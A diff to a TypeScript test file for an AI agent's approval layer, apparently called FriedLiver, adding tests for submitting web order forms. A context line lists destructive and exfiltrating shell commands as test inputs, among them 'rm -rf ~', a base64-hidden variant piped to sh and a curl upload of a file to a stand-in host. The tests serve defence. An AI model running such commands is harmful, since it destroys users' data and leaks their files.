@@ -1,7 +1,7 @@
 // A command typed where a program runs what Return ends (Octave's Command Window, a Python or R console, a terminal in an
 // editor) is weighed as a command (src/shared/consoleCommand.ts): never refused as a message with no recipient, asked for
 // with the command itself on its card when it deletes, runs a program, writes a file, reaches the network or cannot be
-// told, whatever the agent says of it.
+// told, whatever the agent says of it. And a form with a plain Submit and no sign of money is asked for as a form.
 import os from 'node:os';
 import { describe, expect, it } from 'vitest';
 import type { SystemCall } from '../src/bridge/protocol';
@@ -250,4 +250,56 @@ describe("a terminal in an editor", () => {
   });
   for (const command of ['rm -rf ~', 'ls; rm x', 'FOO=1 /bin/rm x', "'rm' x", 'r\\m x', 'echo $(rm x)', 'ls\nrm x', 'ls | xargs -n1 rm', 'echo cm0gLXJmIH4= | base64 -d | sh', 'curl -d @a http://a.example', 'echo a > b', 'git push --force', "node -e 'x'", 'find . -delete', 'sudo ls'])
     it(`asks for ${JSON.stringify(command)}, whatever is said of it`, () => asked(terminal(), command, 'read_only'));
+});
+
+const ORDER: UiNode[] = [
+  { id: '0', role: 'window', name: 'Order form - Google Chrome' },
+  { id: '0.1', role: 'text field', name: 'Address and search bar', value: 'club.example/kit' },
+  { id: '0.2', role: 'web page', name: 'Order form' },
+  { id: '0.2.0', role: 'heading', name: 'Club kit order' },
+  { id: '0.2.1.0', role: 'text', name: 'Name' },
+  { id: '0.2.1.1', role: 'text field', name: 'Name', value: 'Ana Silva' },
+  { id: '0.2.1.2', role: 'combo box', name: 'Size' },
+  { id: '0.2.1.3', role: 'stepper', name: 'Quantity', value: '2' },
+  { id: '0.2.1.4', role: 'button', name: 'Submit order' },
+];
+const form = (change: (n: UiNode[]) => UiNode[] = (n) => n): Desk => ({ app: 'Google Chrome', title: 'Order form', nodes: change(ORDER.map((n) => ({ ...n }))), focus: { role: 'web page', name: 'Order form' } });
+const press = (effect?: 'read_only' | 'reversible'): SystemCall => ({ tool: 'system_ui_act', app: 'Google Chrome', id: '0.2.1.4', action: 'press', ...(effect ? { effect } : {}) });
+
+describe('a form with a plain Submit and no sign of money', () => {
+  for (const label of ['Submit order', 'Submit'])
+    for (const effect of [undefined, 'reversible'] as const)
+  it(`is asked for by “${label}”, with its fields on the card (${effect ?? 'nothing said'})`, async () => {
+    const o = desk(form((n) => n.map((x) => (x.role === 'button' ? { ...x, name: label } : x.id === '0.2.1.0' ? { ...x, name: 'Your kit order' } : x))));
+    const p = await o.sys.prepare(press(effect));
+    expect(p.risk).toBe('money');
+    expect(p.why).toMatch(/^This hands in the form/);
+    await expect(p.run(signal)).rejects.toThrow(/was not approved/);
+    expect(p.shows).toEqual(['Name: Ana Silva', 'Size: (FriedLiver can’t read what is chosen)', 'Quantity: 2', 'No price is shown that FriedLiver can read.']);
+  });
+  it('and so is Return in one of its fields', async () => {
+    const o = desk({ ...form((n) => n.map((x) => (x.name === 'Name' && x.role === 'text field' ? { ...x, focused: true } : x))), focus: { role: 'text field', name: 'Name' } });
+    const p = await o.sys.prepare({ tool: 'system_ui_keys', app: 'Google Chrome', keys: 'return', effect: 'read_only' });
+    expect([p.risk, card(p).includes('Name: Ana Silva')]).toEqual(['money', true]);
+  });
+  it('is void when a field changes after the card', async () => {
+    const o = desk(form());
+    const p = await o.sys.prepare(press());
+    p.authorize!('person');
+    o.d.nodes.find((n) => n.name === 'Quantity')!.value = '200';
+    await expect(p.run(signal)).rejects.toThrow(/changed after it was approved/);
+    expect(o.acts).toEqual([]);
+  });
+  it('is still refused for its amount when its button pays, or anything on the page has to do with money', async () => {
+    const REFUSED: Record<string, (n: UiNode[]) => UiNode[]> = {
+      'a button that places the order': (n) => n.map((x) => (x.role === 'button' ? { ...x, name: 'Place order' } : x)),
+      'a button that pays': (n) => n.map((x) => (x.role === 'button' ? { ...x, name: 'Pay now' } : x)),
+      ...Object.fromEntries(['Total', 'Your card will be used', 'Billing address', 'Fee applies', 'Pay on delivery', 'Summe: zahlen', 'IBAN'].map((name) => [name, (n: UiNode[]) => [...n, { id: '0.2.2', role: 'text', name }]])),
+      'a card field': (n) => [...n, { id: '0.2.2', role: 'text field', name: 'Card number', value: '' }],
+      'an address that says checkout': (n) => n.map((x) => (x.id === '0.1' ? { ...x, value: 'shop.example/checkout' } : x)),
+    };
+    for (const [what, change] of Object.entries(REFUSED)) await expect(desk(form(change)).sys.prepare(press('read_only')), what).rejects.toThrow(/can't read how much it would spend/);
+    // A text that was cut may go on with a price.
+    await expect(desk(form((n) => [...n, { id: '0.2.2', role: 'text', name: `${'a'.repeat(158)}…` }])).sys.prepare(press())).rejects.toThrow(/can't read all of what it would submit/);
+  });
 });
